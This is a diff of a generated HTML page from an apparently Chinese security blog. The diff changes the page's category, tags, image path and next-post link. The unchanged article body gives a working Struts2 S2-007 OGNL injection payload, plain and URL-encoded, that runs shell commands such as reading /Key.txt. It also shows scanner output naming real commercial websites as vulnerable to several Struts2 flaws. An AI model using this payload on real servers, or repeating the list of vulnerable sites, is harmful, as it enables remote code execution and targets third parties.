@@ -13,7 +13,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
 
   
-    <meta name="keywords" content="web安全,框架漏洞,框架漏洞,struts2," />
+    <meta name="keywords" content="漏洞复现,漏洞复现," />
   
 
   <script>
@@ -235,8 +235,8 @@
     
       <span>
         分类 : 
-          <a href="/categories/web%E5%AE%89%E5%85%A8/">
-            web安全
+          <a href="/categories/%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0/">
+            漏洞复现
           </a>
       </span>
     
@@ -252,7 +252,7 @@
   <div class="article-content">
     <div class="markdown-body">
       <p>payload: 在exec后面 加要执行的命令，url编码<br>‘+(#_memberAccess[“allowStaticMethodAccess”]&#x3D;true,#foo&#x3D;new java.lang.Boolean(“false”),#context[“xwork.MethodAccessor.denyMethodExecution”]&#x3D;#foo,@org.apache.commons.io.IOUtils@toString(@java.lang.Runtime@getRuntime().exec(‘cat &#x2F;Key.txt’).getInputStream())) +’<br>url编码:<br>%27%2b(%23_memberAccess%5b%22allowStaticMethodAccess%22%5d%3dtrue%2c%23foo%3dnew+java.lang.Boolean(%22false%22)%2c%23context%5b%22xwork.MethodAccessor.denyMethodExecution%22%5d%3d%23foo%2c%40org.apache.commons.io.IOUtils%40toString(%40java.lang.Runtime%40getRuntime().exec(%27ls+%2f&#x2F;%27).getInputStream()))+%2b%27</p>
-<p><img src="/images/notes/029/image-20210120232135000.png" alt="image-20210120232135000"></p>
+<p><img src="/images/notes/027/image-20210120232135000.png" alt="image-20210120232135000"></p>
 <p>[<em>] <a target="_blank" rel="noopener" href="https://www.allsafe24.com/welcome.action">https://www.allsafe24.com/welcome.action</a> 存在漏洞: S2-007<br>[</em>] <a target="_blank" rel="noopener" href="https://www.allsafe24.com/welcome.action">https://www.allsafe24.com/welcome.action</a> 存在漏洞: S2-019<br>[<em>] <a target="_blank" rel="noopener" href="https://www.allsafe24.com/welcome.action">https://www.allsafe24.com/welcome.action</a> 存在漏洞: S2-037<br>[</em>] <a target="_blank" rel="noopener" href="https://www.allsafe24.com/welcome.action">https://www.allsafe24.com/welcome.action</a> 存在漏洞: S2-devMode<br>[<em>] <a target="_blank" rel="noopener" href="https://www.allsafe24.com/welcome.action">https://www.allsafe24.com/welcome.action</a> 存在漏洞: S2-008<br>[</em>] <a target="_blank" rel="noopener" href="https://www.allsafe24.com/welcome.action">https://www.allsafe24.com/welcome.action</a> 存在漏洞: S2-012<br>[<em>] <a target="_blank" rel="noopener" href="https://www.allsafe24.com/welcome.action">https://www.allsafe24.com/welcome.action</a> 存在漏洞: S2-009<br>[ERROR] <a target="_blank" rel="noopener" href="https://www.allsafe24.com/welcome.action">https://www.allsafe24.com/welcome.action</a> 访问出错: HTTP连接错误<br>[</em>] <a target="_blank" rel="noopener" href="https://www.allsafe24.com/welcome.action">https://www.allsafe24.com/welcome.action</a> 存在漏洞: S2-029<br>[<em>] [<a target="_blank" rel="noopener" href="https://www.allsafe24.com/welcome.action">https://www.allsafe24.com/welcome.action</a> 存在漏洞: S2-015](<a target="_blank" rel="noopener" href="https://www.allsafe24.com/welcome.action">https://www.allsafe24.com/welcome.action</a> 存在漏洞: S2-015)<br>[</em>] <a target="_blank" rel="noopener" href="https://www.shopbop.com/actions/designerindex/viewAllDesigners.action">https://www.shopbop.com/actions/designerindex/viewAllDesigners.action</a> 存在漏洞: S2-015<br>[ERROR] <a target="_blank" rel="noopener" href="https://www.shopbop.com/actions/designerindex/viewAllDesigners.action">https://www.shopbop.com/actions/designerindex/viewAllDesigners.action</a> 访问出错: HTTPSConnectionPool(host&#x3D;’<a target="_blank" rel="noopener" href="http://www.shopbop.com/">www.shopbop.com</a>‘, port&#x3D;443): Read timed out. (read timeout&#x3D;10)<br>[<em>] <a target="_blank" rel="noopener" href="https://www.shopbop.com/actions/designerindex/viewAllDesigners.action">https://www.shopbop.com/actions/designerindex/viewAllDesigners.action</a> 存在漏洞: S2-009<br>[</em>] <a target="_blank" rel="noopener" href="https://www.shopbop.com/actions/designerindex/viewAllDesigners.action">https://www.shopbop.com/actions/designerindex/viewAllDesigners.action</a> 存在漏洞: S2-003<br>[<em>] <a target="_blank" rel="noopener" href="https://www.shopbop.com/actions/designerindex/viewAllDesigners.action">https://www.shopbop.com/actions/designerindex/viewAllDesigners.action</a> 存在漏洞: S2-008<br>[</em>] <a target="_blank" rel="noopener" href="https://www.shopbop.com/actions/designerindex/viewAllDesigners.action">https://www.shopbop.com/actions/designerindex/viewAllDesigners.action</a> 存在漏洞: S2-005<br>[*] <a target="_blank" rel="noopener" href="https://www.shopbop.com/actions/designerindex/viewAllDesigners.action">https://www.shopbop.com/actions/designerindex/viewAllDesigners.action</a> 存在漏洞: S2-013</p>
 
     </div>
@@ -294,14 +294,8 @@
           <i class="iconfont icon-06tags"></i>标签: 
           
           <span class="span--tag">
-            <a href="/tags/%E6%A1%86%E6%9E%B6%E6%BC%8F%E6%B4%9E/">
-              #框架漏洞
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/struts2/">
-              #struts2
+            <a href="/tags/%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0/">
+              #漏洞复现
             </a>
           </span>
           
@@ -332,7 +326,7 @@
     
       <div class="nav-next">
         下一篇:
-        <a href="/2021/01/31/%E9%9D%A2%E8%AF%95%E8%AE%B0%E5%BD%95/" target="_self">面试记录</a>
+        <a href="/2021/02/22/sqlmap%20--sql-shell%20%E4%B8%8E%20--os-shell/" target="_self">sqlmap --sql-shell 与 --os-shell</a>
         <i class="iconfont icon-next"></i>
       </div>
     
